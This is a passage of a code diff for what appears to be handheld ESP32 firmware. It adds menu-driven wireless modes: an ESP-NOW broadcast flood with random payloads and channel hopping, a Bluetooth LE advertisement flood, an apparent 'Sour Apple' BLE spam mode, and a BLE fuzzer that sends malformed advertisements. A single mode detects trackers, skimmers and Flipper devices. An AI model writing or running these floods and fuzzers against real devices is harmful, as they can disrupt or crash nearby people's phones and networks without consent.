+      esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawFuzzScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_ESPNOW_FLOOD) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopEspnowFlood();
+      appState = ST_MENU_RECON; menuSel = 19; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastEspnow) >= 20) {
+      lastEspnow = millis();
+      for (int i = 0; i < 10; i++) {
+        for (int j = 0; j < (int)sizeof(espnowPayload); j++) espnowPayload[j] = (uint8_t)random(256);
+        static const uint8_t bcast[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+        esp_now_send(bcast, espnowPayload, sizeof(espnowPayload));
+        espnowSent++;
+      }
+    }
+    if ((millis() - lastHop) > 500) {
+      lastHop = millis();
+      reconChannel = (reconChannel % 13) + 1;
+      esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawEspnowScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_FLOOD) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopBleFlood();
+      appState = ST_MENU_RECON; menuSel = 20; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastBleFlood) >= 40) {
+      lastBleFlood = millis();
+      uint16_t company = (uint16_t)random(0xFFFF);
+      uint8_t data[24];
+      for (int i = 0; i < 24; i++) data[i] = (uint8_t)random(256);
+      BLEAdvertisementData ad;
+      ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+      ad.setManufacturerData(company, data, 24);
+      ad.setName("VEX" + String(random(10000)));
+      BLEAdvertising adv = BLE.getAdvertising();
+      adv.setAdvertisementData(ad);
+      adv.start();
+      delay(15);
+      adv.stop();
+      bleFloodSent++;
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawBleFloodScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_SOUR) {
+    sourTick();
+    if (M5.BtnA.wasPressed()) {
+      sourMode = (sourMode + 1) % SOUR_MODE_COUNT;
+      drawSourScreen();
+    }
+    if (M5.BtnB.pressedFor(800)) {
+      stopSourApple();
+      appState = ST_MENU_RECON; menuSel = 21; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawSourScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_DETECT) {
+    if (M5.BtnA.wasPressed() || M5.BtnB.pressedFor(800)) {
+      stopBleDetect();
+      appState = ST_MENU_RECON; menuSel = 22; drawMenu(true);
+      return;
+    }
+    int threats = 0;
+    for (int i = 0; i < bleCount; i++)
+      if (bleDevices[i].tracker || bleDevices[i].kind == "Skimmer suspect" || bleDevices[i].kind == "Flipper")
+        threats++;
+    if (threats > detectLastThreats) {
+      detectAlerts += (threats - detectLastThreats);
+      if (soundOn) M5.Speaker.tone(2800, 300);
+    }
+    detectLastThreats = threats;
+    if ((millis() - lastDetectRedraw) > 800) {
+      lastDetectRedraw = millis();
+      drawDetectScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_FUZZ) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopBleFuzz();
+      appState = ST_MENU_RECON; menuSel = 23; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastBleFuzz) >= 80) {
+      lastBleFuzz = millis();
+      int pidx = (int)(bleFuzzSent % BLE_FUZZ_N);
+      BLEAdvertisementData ad;
+      if (pidx == 0) {
+        // OverLongName: 30-char name to push BLE AD limits
+        ad.setName("FUZZ_OVERFLOW_SSID_VERY_LONG!!");
+        ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+      } else if (pidx == 1) {
+        // InvalidFlags
+        uint8_t raw[3] = {0x02, 0x01, 0xFF};
+        ad.addData(raw, 3);
+      } else {
+        // Manufacturer data with the fuzz pattern
+        uint16_t company = (pidx % 2 == 0) ? 0x0000 : 0xFFFF;
+        ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+        ad.setManufacturerData(company, BLE_FUZZ_PATTERNS[pidx].data, BLE_FUZZ_PATTERNS[pidx].dataLen);
+      }
+      BLEAdvertising adv = BLE.getAdvertising();
+      adv.setAdvertisementData(ad);
+      adv.start();
+      delay(30);
+      adv.stop();
+      bleFuzzSent++;
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawBleFuzzScreen();
     }
     return;
   }
